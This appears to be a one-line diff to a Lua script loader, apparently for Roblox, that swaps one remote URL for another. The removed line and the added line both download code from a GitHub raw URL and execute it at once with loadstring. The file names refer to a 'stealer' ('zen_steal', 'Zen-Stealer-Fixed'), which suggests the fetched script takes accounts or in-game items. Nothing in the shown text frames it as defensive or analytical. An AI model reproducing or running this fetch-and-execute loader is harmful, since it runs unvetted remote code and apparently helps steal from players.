@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/zen-account/Main/refs/heads/main/zen_steal.lua.txt"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/zen-account/Main/refs/heads/main/Zen-Stealer-Fixed.txt"))()
